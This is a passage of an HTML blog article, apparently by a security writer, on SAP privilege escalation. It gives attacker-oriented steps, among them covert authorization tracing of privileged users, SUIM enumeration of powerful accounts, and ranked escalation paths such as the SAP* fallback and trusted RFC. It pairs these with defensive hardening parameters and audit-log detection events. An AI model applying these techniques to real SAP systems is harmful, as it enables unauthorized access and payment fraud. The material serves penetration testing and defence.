+<span class="cmt">Step 1: SUIM → Users by Complex Selection Criteria → Authorizations</span>
+
+<span class="cmt">Step 2: Enter first auth object (Vendor Create)</span>
+Object: F_LFA1_BUK
+Field:  ACTVT = 01 (Create)
+
+<span class="cmt">Step 3: Add second auth object (Payment)</span>
+Object: F_PAYR_BUK
+Field:  ACTVT = 01 OR F_BKPF_BUK ACTVT = 01
+
+<span class="cmt">Step 4: Execute → List of users with BOTH authorizations</span>
+<span class="cmt">         These users can create a vendor AND initiate payment</span>
+<span class="cmt">         = Complete Fraud Chain with no second approval needed</span></pre>
+  </div>
+
+  <!-- ══════════════════════════════════════════ -->
+  <h2 id="technical"><span class="sec-num">05</span> Technical Exploitation — Key Transactions</h2>
+
+  <div class="table-wrap">
+    <table>
+      <thead>
+        <tr><th>Transaction</th><th>What It Does</th><th>Attacker Use</th><th>Risk</th></tr>
+      </thead>
+      <tbody>
+        <tr><td><code>SU01</code></td><td>User maintenance</td><td>Create/modify users, reset passwords, assign roles</td><td class="risk-c">CRITICAL</td></tr>
+        <tr><td><code>PFCG</code></td><td>Role maintenance</td><td>Modify roles to add wildcard permissions, create new privileged roles</td><td class="risk-c">CRITICAL</td></tr>
+        <tr><td><code>SE16 / SE16N</code></td><td>Table browser</td><td>Read/edit any table (USR02, AGR_USERS, RFCDES)</td><td class="risk-c">CRITICAL</td></tr>
+        <tr><td><code>SE38 / SA38</code></td><td>ABAP editor/runner</td><td>Execute arbitrary ABAP code → OS commands, user creation</td><td class="risk-c">CRITICAL</td></tr>
+        <tr><td><code>SM59</code></td><td>RFC destinations</td><td>View/modify connections to other SAP systems, extract stored passwords</td><td class="risk-c">CRITICAL</td></tr>
+        <tr><td><code>SM30</code></td><td>Table maintenance</td><td>Maintain authorization-relevant tables (auth groups, etc.)</td><td class="risk-h">HIGH</td></tr>
+        <tr><td><code>SU53</code></td><td>Auth failure display</td><td>Shows EXACTLY what auth object/field blocked a user — roadmap for what to grant</td><td class="risk-m">MEDIUM (info)</td></tr>
+        <tr><td><code>STAUTHTRACE</code></td><td>Auth trace</td><td>Records all auth checks for a user — find missing auths to copy from another user</td><td class="risk-h">HIGH (footprint)</td></tr>
+        <tr><td><code>SM21</code></td><td>System log</td><td>Read system events — find other users, errors, technical users</td><td class="risk-m">MEDIUM</td></tr>
+        <tr><td><code>SU10</code></td><td>Mass user change</td><td>Bulk-reset passwords or unlock multiple users at once</td><td class="risk-c">CRITICAL</td></tr>
+      </tbody>
+    </table>
+  </div>
+
+  <h3>STAUTHTRACE — The Privilege Discovery Tool</h3>
+
+  <p>This is a gem that both attackers and defenders should know. <code>STAUTHTRACE</code> (or the older <code>ST01</code>) records every single <code>AUTHORITY-CHECK</code> call made during a session — success or failure. As an attacker, you can use it to:</p>
+
+  <div class="steps">
+    <div class="step">
+      <span class="step-num">1</span>
+      <div class="step-body">
+        <div class="step-title">Enable trace on a target user without their knowledge</div>
+        <div class="step-detail">If you have SM19/STAUTHTRACE access, activate a trace for any user ID. Every auth check they trigger is recorded with full object, field, and value details.</div>
+      </div>
+    </div>
+    <div class="step">
+      <span class="step-num">2</span>
+      <div class="step-body">
+        <div class="step-title">Analyze what a privileged user's role contains</div>
+        <div class="step-detail">Run the trace on a high-privilege user. The successful auth checks show you exactly which objects and field values their roles grant — a blueprint for what you need to escalate.</div>
+      </div>
+    </div>
+    <div class="step">
+      <span class="step-num">3</span>
+      <div class="step-body">
+        <div class="step-title">Identify missing auths needed for your own escalation</div>
+        <div class="step-detail">Run the trace on your own user when accessing a restricted transaction. Failed checks show what objects you need. Cross-reference with a user who has access → find the delta → find the escalation path.</div>
+      </div>
+    </div>
+  </div>
+
+  <!-- ══════════════════════════════════════════ -->
+  <h2 id="suim"><span class="sec-num">06</span> Enumeration with SUIM — The Attacker's Best Friend</h2>
+
+  <p>Transaction <code>SUIM</code> (System User Information System) is SAP's built-in reporting tool for user and authorization data. A pentester with basic dialog user access and SUIM visibility can map the entire privilege landscape of the system.</p>
+
+  <div class="code-block">
+    <div class="code-header"><div class="dots"><span></span><span></span><span></span></div><span class="code-lang">text — key SUIM queries for pentesters</span></div>
+    <pre><span class="hd">SUIM → Users</span>
+├── Users by Authorization Values
+│   ├── Find all users with S_DEVELOP ACTVT=01/02 → RCE candidates
+│   ├── Find all users with S_USER_GRP ACTVT=01 → can create users
+│   ├── Find all users with S_RFC RFC_NAME=* → wildcard RFC access
+│   └── Find all users with S_TABU_DIS ACTVT=02 → table edit access
+│
+├── Users with Profile SAP_ALL or SAP_NEW
+│   └── Direct query → list of god-mode users
+│
+└── Users by Complex Selection (multiple objects simultaneously)
+    └── SoD conflict detection without GRC
+
+<span class="hd">SUIM → Roles</span>
+├── Roles by Authorization Values
+│   └── Find which roles contain dangerous auth objects
+├── Roles by User → reverse lookup: what does this user have?
+└── Where-used for roles → which users have this role?
+
+<span class="hd">SUIM → Profiles</span>
+├── Profiles by Authorization Values
+└── Users with Profile SAP_ALL (direct profile assignment, not via role)</pre>
+  </div>
+
+  <div class="callout tip">
+    <div><strong>Basis Tip:</strong> Restrict SUIM access in production. Open access gives any user a complete map of who has what permissions — useful input for a privilege escalation attempt. SUIM should require <code>S_USER_INFO</code> authorization.</div>
+  </div>
+
+  <!-- ══════════════════════════════════════════ -->
+  <h2 id="basis-view"><span class="sec-num">07</span> Basis Security — What to Lock Down</h2>
+
+  <h3>7.1 Role Design Principles</h3>
+
+  <p>The most common root cause of SAP privilege escalation is poor role design during initial implementation. Teams copy SAP standard roles (which are intentionally broad for template purposes), strip a few transactions, and call it done — leaving dozens of dangerous auth objects intact.</p>
+
+  <div class="code-block">
+    <div class="code-header"><div class="dots"><span></span><span></span><span></span></div><span class="code-lang">abap — PFCG role audit: find wildcards</span></div>
+    <pre><span class="cmt">* Run in SE16N to find all roles with wildcard authorization values</span>
+<span class="cmt">* Table AGR_1251 contains all authorization field values per role</span>
+
+SELECT agr_name, object, auth, field, low, high
+FROM agr_1251
+WHERE ( low  = <span class="str">'*'</span> OR high = <span class="str">'*'</span> )
+  AND object IN (<span class="str">'S_TCODE'</span>, <span class="str">'S_DEVELOP'</span>, <span class="str">'S_USER_GRP'</span>,
+                 <span class="str">'S_RFC'</span>, <span class="str">'S_TABU_DIS'</span>, <span class="str">'S_DATASET'</span>)
+ORDER BY object, agr_name.</pre>
+  </div>
+
+  <h3>7.2 Critical Profile Parameters for Authorization</h3>
+
+  <div class="table-wrap">
+    <table>
+      <thead>
+        <tr><th>Parameter</th><th>Secure Value</th><th>What It Does</th></tr>
+      </thead>
+      <tbody>
+        <tr><td><code>auth/no_check_in_some_cases</code></td><td><code>N</code></td><td>If Y, skips auth checks on certain RFC calls — major bypass risk</td></tr>
+        <tr><td><code>auth/object_disabling_active</code></td><td><code>N</code></td><td>If Y, allows disabling auth objects globally — dangerous shortcut</td></tr>
+        <tr><td><code>login/no_automatic_user_sapstar</code></td><td><code>1</code></td><td>Disables the SAP* backdoor if user is deleted</td></tr>
+        <tr><td><code>rdisp/restrict_func</code></td><td><code>1</code></td><td>Restricts certain dangerous functions like /H debug mode</td></tr>
+        <tr><td><code>auth/check_value_logging</code></td><td><code>1</code></td><td>Enables logging of auth check failures for SM20</td></tr>
+        <tr><td><code>auth/tcodes_not_checked</code></td><td><em>empty</em></td><td>Lists T-codes that bypass auth check — should be empty in PRD</td></tr>
+      </tbody>
+    </table>
+  </div>
+
+  <h3>7.3 User Type Controls</h3>
+
+  <div class="highlight-box">
+    <h4>SAP User Types and Security Implications</h4>
+    <p>Not all users are equal in SAP. The <em>user type</em> in SU01 directly controls what the account can do and how it authenticates:</p>
+    <div class="table-wrap">
+      <table>
+        <thead><tr><th>Type</th><th>Code</th><th>Can Dialog Login</th><th>Risk if Compromised</th></tr></thead>
+        <tbody>
+          <tr><td>Dialog</td><td>A</td><td>Yes</td><td class="risk-c">CRITICAL — interactive access</td></tr>
+          <tr><td>System</td><td>B</td><td>No (no password expiry)</td><td class="risk-h">HIGH — persistent, no lockout</td></tr>
+          <tr><td>Communication</td><td>C</td><td>No</td><td class="risk-h">HIGH — RFC/BAPI access</td></tr>
+          <tr><td>Service</td><td>S</td><td>Yes (multiple simultaneous)</td><td class="risk-c">CRITICAL — web service accounts, no lockout</td></tr>
+          <tr><td>Reference</td><td>L</td><td>No (template only)</td><td class="risk-m">MEDIUM — permissions inherited by others</td></tr>
+        </tbody>
+      </table>
+    </div>
+    <p style="margin-top:.8rem; font-size:.9rem; color:var(--muted2);">Service users (type S) are the most dangerous — they can have multiple parallel sessions, don't lock out after failed attempts, and are often used for Fiori and web service accounts with overly broad permissions.</p>
+  </div>
+
+  <!-- ══════════════════════════════════════════ -->
+  <h2 id="detection"><span class="sec-num">08</span> Detection — What to Monitor</h2>
+
+  <p>From a Basis Security perspective, these are the events that should trigger alerts in your SIEM or be reviewed daily in SM20:</p>
+
+  <div class="code-block">
+    <div class="code-header"><div class="dots"><span></span><span></span><span></span></div><span class="code-lang">text — SAP Security Audit Log (SM20) critical events</span></div>
+    <pre><span class="hd">USER MANAGEMENT — Monitor Always</span>
+EU1   User created
+EU2   User changed (especially profile/role assignments)
+EU3   User deleted
+EU5   User locked / unlocked
+EU6   Password changed (especially for SAP*, DDIC)
+
+<span class="hd">AUTHORIZATION ATTACKS — High Priority</span>
+AUB   Authorization check failure (repeated = brute-force or privilege probe)
+AU2   Login with emergency user (SAP* fallback)
+CU2   Client settings changed (e.g., debug enabled)
+
+<span class="hd">DEVELOPMENT / CODE EXECUTION — Critical in Production</span>
+DU9   ABAP debugger activated  ← ALWAYS alert on this in PRD
+BU2   Report started via SA38/SE38
+BU5   ABAP program created or modified in production
+
+<span class="hd">RFC ATTACKS</span>
+RFI   RFC/CPIC logon — especially failed attempts on SAPCPIC/DDIC
+CUZ   RFC destination accessed (SM59 sensitive destinations)
+
+<span class="hd">TABLE ACCESS</span>
+DL    Table entry changed via SM30/SE16N edit (especially USR02, AGR_USERS)</pre>
+  </div>
+
+  <hr/>
+
+  <div class="highlight-box">
+    <h4>Summary — Privilege Escalation Paths Ranked</h4>
+    <div class="table-wrap">
+      <table>
+        <thead><tr><th>Path</th><th>Starting Point</th><th>End State</th><th>Likelihood</th></tr></thead>
+        <tbody>
+          <tr><td>Debug bypass (S_DEVELOP)</td><td>Any user with debug auth</td><td>Any transaction bypassed</td><td class="risk-c">Very Common</td></tr>
+          <tr><td>SE38 ABAP execution</td><td>Developer or power user</td><td>OS commands, SAP_ALL</td><td class="risk-c">Common</td></tr>
+          <tr><td>SE16N table edit (AGR_USERS)</td><td>Report/table access user</td><td>Any role on any user</td><td class="risk-h">Moderate</td></tr>
+          <tr><td>SU01 create + role assign (SoD)</td><td>Helpdesk role</td><td>New admin account</td><td class="risk-h">Moderate</td></tr>
+          <tr><td>SAP* backdoor (deleted user)</td><td>No local account needed</td><td>SAP_ALL</td><td class="risk-h">Moderate if unchecked</td></tr>
+          <tr><td>Firefighter ID abuse</td><td>Emergency access user</td><td>SAP_ALL equivalent</td><td class="risk-h">Common in GRC shops</td></tr>
+          <tr><td>Trusted RFC (DEV→PRD)</td><td>PRD-connected DEV access</td><td>Full PRD control</td><td class="risk-c">Common in landscapes</td></tr>
+        </tbody>
+      </table>
+    </div>
+  </div>
+
+  <hr/>
+
+  <p style="color:var(--muted2); font-style:italic; font-size:.95rem;">
+    The escalation paths covered here are consistently observed across SAP environments because the platform's complexity makes it easy to over-grant and hard to audit. The authorization model is sound in theory; the implementation is where it breaks.
+  </p>
+
+  <div style="margin-top:1.8rem; display:flex; gap:.5rem; flex-wrap:wrap;">
+    <span class="tag t-purple">privilege-escalation</span>
+    <span class="tag t-red">sap-security</span>
+    <span class="tag t-blue">authorization</span>
+    <span class="tag t-yellow">sod</span>
+    <span class="tag t-green">basis</span>
+    <span class="tag t-orange">abap</span>
+  </div>
+
+</main>
+
+<footer>
+  <p>© 2026 MajidSec &nbsp;·&nbsp; <a href="#">GitHub</a> &nbsp;·&nbsp; <a href="#">LinkedIn</a></p>
+  <p style="margin-top:.4rem; font-size:.6rem; color:var(--muted);">Built with Jekyll · GitHub Pages</p>
+</footer>
+
+</body>
+</html>
